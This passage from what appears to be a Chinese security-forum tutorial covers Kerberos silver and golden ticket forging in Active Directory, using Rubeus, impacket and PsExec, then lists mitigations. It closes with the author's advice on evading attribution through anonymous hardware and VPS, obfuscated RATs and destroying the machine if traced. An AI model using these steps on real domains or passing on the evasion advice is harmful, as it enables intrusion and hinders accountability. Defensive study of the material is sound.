+<font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; "><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/211108203179d6a8129b2f0604.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/211108203179d6a8129b2f0604.png" class="size-full visible animated" width="480px"></a></div><br>
+</font></font><br>
+<font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; ">生成的文件：</font></font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111082300130f0d87f58218cd.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111082300130f0d87f58218cd.png" class="size-full visible animated" width="382px"></a></div></font><br>
+<font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; ">用 Rubeus 将票据注入内存，最后 PsExec 连接目标：</font></font><br>
+<font color="#333333"><font face="-apple-system, BlinkMacSystemFont, &amp;quot; "><div id="code24"><pre><code>Rubeus.exe ptt /ticket:ticket.kirbi</code></pre></div><br>
+</font></font><font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/21110823017c75356de9b67dd6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/21110823017c75356de9b67dd6.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5"><br>
+</font><strong>Linux</strong><br>
+<br>
+<font size="5">在kali linux，我们可以使用 impacket 的 ticketer.py 来制作白银票据，然后设置 KRB5CCNAME 环境变量，最后使用 psexec.py 连接目标服务：</font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111082302a6a910b673ddc9df.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111082302a6a910b673ddc9df.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<br>
+<strong><font size="6"><font color="#8b0000">7. 黄金票据（Golden ticket）</font></font></strong><br>
+<br>
+<font size="5">当域内有可疑行为时，管理员通常会修改域控管理员密码来避免攻击者进一步攻击，但通常会忘记修改 krbtgt 的密码，导致攻击者可以利用此来进行权限维持。在域环境中所有的票据都是由 krbtgt 生成，获取了 krbtgt 的 NTLM 或 AES-256 我们就可以伪造域内任意用户的身份去访问其他服务。</font><br>
+<strong>制作/伪造一张黄金票据需要的信息：</strong><br>
+<br>
+<ul><li><font size="5">需要伪造的域管理员名称</font></li><li><font size="5">域 SID</font></li><li><font size="5">目标服务器的 FQDN（ 全称域名 ）</font></li><li><font size="5">Krbtgt 的 Hash NTLM 值或 AES-256 值</font></li></ul><strong><br>
+Windows</strong><br>
+<br>
+<font size="5">在一台拥有域管理员权限的域服务账户主机（ Win10Client002 ）上抓取 krbtgt hash 的 NTLM 。</font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111082302085d5ebb73c4a059.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111082302085d5ebb73c4a059.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/21110823027a60ab14feae2868.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/21110823027a60ab14feae2868.png" class="size-full visible animated" width="131px"></a></div></font><br>
+<font size="5">同样生成文件后，我们回到 Win10Client001，用其制作一张黄金票据：</font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/211108230388bf47a01d9de594.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/211108230388bf47a01d9de594.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5">用 Rubeus 将金票注入后，连接目标：</font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111082303e5e7ba3e20cde2e0.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111082303e5e7ba3e20cde2e0.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<br>
+<strong>Linux</strong><br>
+<br>
+<font size="5">使用 impacket 的 ticketer.py 来制作白银票据，然后设置 KRB5CCNAME 环境变量，最后使用 psexec.py 连接目标服务。跟银票差不多的操作，只是这里不需要再去指定 -SPN：</font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/21110823044c8319fea0db918b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/21110823044c8319fea0db918b.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<font size="5">连接成功：</font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/211108230442522484cf54fa38.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/211108230442522484cf54fa38.png" class="size-full visible animated" width="480px"></a></div></font><br>
+<br>
+<strong><font size="6"><font color="#8b0000">防御措施</font></font></strong><br>
+<strong>为了防止或减轻许多此类 Kerberos 攻击，可以实施一系列策略，一些示例如下：</strong><strong><font color="#8b0000"><br>
+</font></strong><br>
+<ul><li><font size="5"><strong>启用强密码策略</strong>：第一步是避免在域用户帐户中使用弱口令，我们应该实施强密码策略，要确保在 Active Directory 域上启用复杂密码的选项。还要将密码中一些常见且容易被预测的术语，例如公司名称、年份或月份名称、生日日期等列入黑名单，因为这些信息容易被黑客用来做爆破字典。</font></li><li><font size="5"><strong>避免没有预认证的账户</strong>：如果可以的话，尽量所有账户都勾选上 “账户必须启用 Kerberos 预认证”。如果无法避免的话，我们就要特别注意这些特殊的帐户并创建具有高度复杂性的伪随机密码。</font></li><li><font size="5"><strong>避免代表用户帐户执行服务</strong>：避免在域用户帐户上下文中运行的服务，如果使用特殊用户帐户启动域服务（SPN），那么请为该帐户生成强伪随机密码。</font></li><li><font size="5"><strong>验证 PAC</strong>：启用 PAC 验证以避免 Silver Ticket 等攻击；要启用此检查，请将子项<i>HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\Lsa\Kerberos\Parameters </i>中的值 <i>ValidateKdcPacSignature</i> (DWORD)设置为 1。</font></li><li><font size="5"><strong>定期更改密码</strong>：设置策略以确保用户定期修改用户密码，例如每 2 到 4 个月。作为特殊情况，还应定期更改 <i>krbtgt</i> 帐户密码，因为该密钥用于创建 TGT。还可以使用脚本 <font color="#4169e1"><u>https://gallery.technet.microsoft.com/Reset-the-krbtgt-account-581a9e51</u></font>。要注意：因为缓存的原因 所有 <i>krbtgt</i> 的密码必须修改两次才能使当前域票据无效 。还有一个要注意的：域的功能级别必须等于或高于 Windows Server 2008，才能操作 <i>krbtgt </i>帐户凭据。</font></li><li><font size="5"><strong>禁用 Kerberos 弱加密类型</strong>：只允许使用 AES 密钥进行 Kerberos 加密。建议监视具有较低加密级别（如 RC4）的 Kerberos 请求，因为攻击工具通常会使用该请求。</font></li></ul><font size="5"><br>
+<br>
+因为篇幅太长，这里不再列举，更详细的可以看这份 <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.microsoft.com%2Fen-us%2Fdownload%2Fdetails.aspx%3Fid%3D36036" target="_blank"><font color="#4169e1">Microsoft 发布的指南</font></a>，其中解释了预防和缓解此类攻击更详细的方法；<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2111/2111082304c8f49c18a4721d3a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2111/2111082304c8f49c18a4721d3a.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+------------------------------------------------------------------------------------------------------------------------------------------------<br>
+这是一篇比较基础的域渗透文章，所以文中是<font color="#ff0000">测试环境，实战中要注意的点很多：</font>比如psexec.exe和psexex.py早已被淘汰了，该使用wmiexec等更隐蔽的工具。还有相关工具的免杀（这个坛子里也有一些文讲这个）、动静大小、还有通信隐蔽等等....<br>
+<br>
+关于通信隐蔽的问题，我是这么做的：匿名买的四件套+一台匿名买的电脑+物理机断网（从买的那一刻起断网。软件什么的全部离线安装）、虚拟机联网+操作系统安全基线配置（如关掉win自带的一些配置、虚拟机和物理机藕断丝连的配置、端口等等...）+手动找的VPN和匿名买的VPS。其中还有很多细节如自己写的RAT是否做好了混淆、加密、免杀等等这些细节什么的。一般这样去隐蔽就算被溯源到所有的代理，对方很大可能也只能摸到虚拟机。（ 如果对方虚拟机逃逸，就把电脑销毁了跑路 ）<br>
+<br>
+文到这里截止，图太多了，可能会有上传错的情况，表哥们如看到图文不对的情况说一下，谢谢！<img src="images/smilies/default/bq8.gif" smilieid="452" border="0" alt=""><br>
+<br>
+自评 TCV 3</font></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/44/68_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-14468.html"><span class="gif_rain" style="color: #FF0478; text-shadow: 2px 2px 5px #007CFF; font-weight: 800;">楚门</span></a><span class="posts">6篇文章</span><span class="posts">438篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">微信公众号：深潜之眼<br>
+Blog：www.kalpa0129.com<br>
+专注定向攻击</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
